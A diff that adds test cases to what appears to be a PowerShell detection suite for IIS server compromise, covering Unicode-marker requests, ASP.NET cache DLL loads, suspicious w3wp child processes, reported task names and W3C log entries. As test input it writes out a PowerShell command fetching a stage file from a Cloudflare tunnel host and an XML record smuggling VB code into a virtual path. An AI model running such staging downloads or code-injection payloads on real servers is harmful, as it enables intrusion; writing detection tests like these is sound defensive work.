@@ -69,6 +69,8 @@ filename_pattern,DeviceHealth_marker_?.txt,marker,correlation,test,Unsupported w
     Assert-True (@(Test-NemesRequest '/images/.../test.png').Count -eq 0) 'Traversal alone is not enough'
     Assert-True (@(Test-NemesRequest '/ClientWebServic/') -contains 'IIS-CLIENTWEBSERVIC-PROBE') 'Field Effect misspelled ClientWebServic path'
     Assert-True (@(Test-NemesRequest '/folder/test.aspz') -contains 'IIS-ASPZ-EXTENSION-PROBE') 'Field Effect aspz pre-exploitation probe'
+    Assert-True (@(Test-NemesRequest '/Windows/WinSxS/app/aspnet_webadmin/x%E2%80%A8y/default.aspx') -contains 'IIS-REQUEST-ASPWEBADMIN-UNICODE') 'WinSxS aspnet_webadmin Unicode marker request'
+    Assert-True (-not (@(Test-NemesRequest '/Windows/WinSxS/app/aspnet_webadmin/default.aspx') -contains 'IIS-REQUEST-ASPWEBADMIN-UNICODE')) 'aspnet_webadmin correlation requires a Unicode marker'
     $ls = [string][char]0x2028; $rq = [string][char]0x201D
     $evilRecord = '<?xml version="1.0" encoding="utf-8"?><preserve resultType="3" virtualPath="/(X(A))/:' + $rq + ',1)' + $ls +
         '#If P=0' + $ls + 'Shared Sub New' + $ls + 'HttpContext.Current.Response.Write(Environment.MachineName)/.../Windows/WinSxS/c/default.aspx" hash="1" assembly="App_Web_default.aspx.1d048950.bdd2djhb" />'
@@ -94,6 +96,8 @@ filename_pattern,DeviceHealth_marker_?.txt,marker,correlation,test,Unsupported w
     Assert-True ($load.Kind -eq 'AppWeb' -and $load.Assembly -eq 'App_Web_default.aspx.1d048950.bdd2djhb') 'Sysmon 7 App_Web load extracts assembly name'
     $mcbuilderLoad = Test-NemesImageLoad 'C:\Windows\Microsoft.NET\Framework\v4.0.30319\mcbuilder.exe' 'C:\ProgramData\mrmcoreR.dll'
     Assert-True ($mcbuilderLoad.Kind -eq 'ReportedDllLoad') 'Huntress mcbuilder.exe/mrmcoreR.dll load'
+    $phoenixLoad = Test-NemesImageLoad 'C:\Windows\System32\inetsrv\w3wp.exe' 'C:\Windows\Microsoft.NET\Framework64\v4.0.30319\Temporary ASP.NET Files\root\1a\2b\startup.dll'
+    Assert-True ($phoenixLoad.Kind -eq 'AspNetCacheDll') 'PHOENIX ASP.NET cache DLL load by IIS worker'
     Assert-True ($null -eq (Test-NemesImageLoad 'C:\Windows\System32\notepad.exe' 'C:\ProgramData\mrmcoreR.dll')) 'Unrelated process DLL load is not classified'
     Assert-True ((Test-NemesImageLoad 'w3wp.exe' 'C:\Users\Public\Music\sspicli.dll').Kind -eq 'StagingDirectory') 'Sysmon 7 module from Public profile'
     Assert-True ((Test-NemesImageLoad 'w3wp.exe' 'C:\Windows\Temp\x.dll').Kind -eq 'StagingDirectory') 'Sysmon 7 module from Windows Temp'
@@ -135,6 +139,10 @@ filename_pattern,DeviceHealth_marker_?.txt,marker,correlation,test,Unsupported w
     Assert-True (@(Test-NemesProcess 'whoami.exe' 'w3wp.exe' 'whoami') -contains 'IIS-SUSPICIOUS-CHILD') 'Direct discovery child without cmd'
     Assert-True (@(Test-NemesProcess 'vbc.exe' 'w3wp.exe' '') -contains 'IIS-VB-COMPILER') 'VB compiler is a low-specificity lead'
     Assert-True (@(Test-NemesProcess 'MSBuild.exe' 'w3wp.exe' 'MSBuild.exe') -contains 'IIS-MSBUILD-CHILD') 'IIS worker launching MSBuild'
+    Assert-True (@(Test-NemesProcess 'powershell.exe' 'w3wp.exe' 'powershell.exe -c "iwr https://random.trycloudflare.com/stage.txt"') -contains 'IIS-POWERSHELL-CLOUDFLARE-TXT') 'IIS PowerShell Cloudflare TXT download'
+    Assert-True (@(Test-NemesProcess 'powershell.exe' 'explorer.exe' 'iwr https://random.trycloudflare.com/stage.txt').Count -eq 0) 'Cloudflare TXT download outside IIS ancestry is not the direct-child rule'
+    Assert-True (-not (@(Test-NemesProcess 'powershell.exe' 'w3wp.exe' 'iwr https://trycloudflare.com/stage.txt') -contains 'IIS-POWERSHELL-CLOUDFLARE-TXT')) 'Cloudflare base host does not match the reported tunnel subdomain shape'
+    Assert-True (-not (@(Test-NemesProcess 'powershell.exe' 'w3wp.exe' 'powershell.exe Get-Date') -contains 'IIS-POWERSHELL-CLOUDFLARE-TXT')) 'Ordinary IIS PowerShell child does not get the Cloudflare TXT classification'
     Assert-True (@(Test-NemesProcess 'MSBuild.exe' 'cmd.exe' 'MSBuild.exe').Count -eq 0) 'Normal MSBuild without IIS parent is not the direct-child rule'
     Assert-True (@(Test-NemesProcess 'C:\Windows\System32\notepad.exe' 'C:\Windows\System32\inetsrv\w3wp.exe' '"C:\Windows\System32\notepad.exe"') -contains 'IIS-NOTEPAD-CHILD') 'IIS worker launching notepad without arguments'
     Assert-True (@(Test-NemesProcess 'notepad.exe' 'w3wp.exe' 'notepad.exe C:\temp\notes.txt').Count -eq 0) 'Notepad with a document argument is not the Sophos correlation'
@@ -156,6 +164,10 @@ filename_pattern,DeviceHealth_marker_?.txt,marker,correlation,test,Unsupported w
     Assert-True (Test-NemesAutohuntTaskName '\Microsoft\Windows\WinDefUpd') 'Autohunt WinDefUpd task'
     Assert-True (Test-NemesAutohuntTaskName 'WinDefUpdBoot') 'Autohunt WinDefUpdBoot task'
     Assert-True (-not (Test-NemesAutohuntTaskName 'WinDefUpdate')) 'Similar task name is not the reported task'
+    foreach ($name in @('WinComponent', '\WinUpdate', '\Microsoft\Windows\WinWatchdog')) {
+        Assert-True (Test-NemesReportedTaskName $name) "Reported ARTEX task $name"
+    }
+    Assert-True (-not (Test-NemesReportedTaskName 'WindowsUpdate')) 'Similar ARTEX task name is not matched'
     Assert-True (Test-NemesTemporaryArtifact 'C:\Windows\System32\inetsrv\w3wp.exe' 'C:\Windows\Temp\nms') 'AhnLab TEMP nms artifact under IIS ancestry'
     Assert-True (Test-NemesTemporaryArtifact 'w3wp.exe' 'C:\Users\pool\AppData\Local\Temp\nn.txt') 'AhnLab TEMP nn.txt artifact under IIS ancestry'
     Assert-True (Test-NemesTemporaryArtifact 'w3wp.exe' 'C:\Windows\Temp\o') 'COGNNA TEMP o artifact'
@@ -274,6 +286,13 @@ filename_pattern,DeviceHealth_marker_?.txt,marker,correlation,test,Unsupported w
     $mozillaUnicode = @(Read-NemesW3CLog $log ([datetime]'2026-12-12T00:00:00Z').ToUniversalTime() ([datetime]'2026-12-13T00:00:00Z').ToUniversalTime() $iocs |
         Where-Object Rule -eq 'IIS-MOZILLA-UNICODE-PATH')
     Assert-True ($mozillaUnicode.Count -eq 1 -and $mozillaUnicode[0].Line -eq 2) 'Mozilla/5.0 plus Unicode quote/line separator is a correlated request lead'
+    @(
+        '#Fields: date time c-ip cs-method cs-uri-stem cs-uri-query sc-status'
+        '2026-12-12 16:00:04 198.51.100.9 GET /Windows/WinSxS/app/aspnet_webadmin/a%E2%80%9C/default.aspx - 404'
+    ) | Set-Content $log -Encoding UTF8
+    $aspWebAdmin = @(Read-NemesW3CLog $log ([datetime]'2026-12-12T00:00:00Z').ToUniversalTime() ([datetime]'2026-12-13T00:00:00Z').ToUniversalTime() $iocs |
+        Where-Object Rule -eq 'IIS-REQUEST-ASPWEBADMIN-UNICODE')
+    Assert-True ($aspWebAdmin.Count -eq 1 -and $aspWebAdmin[0].Severity -eq 'High') 'WinSxS aspnet_webadmin Unicode W3C request is High'
     @(
         '#Fields: date time c-ip c-port s-ip s-port cs-version cs-method cs-uri sc-status s-siteid s-reason s-queuename'
         "2026-12-09 03:00:00 192.0.2.9 50000 192.0.2.1 443 HTTP/1.1 GET $encoded 400 - BadRequest -"
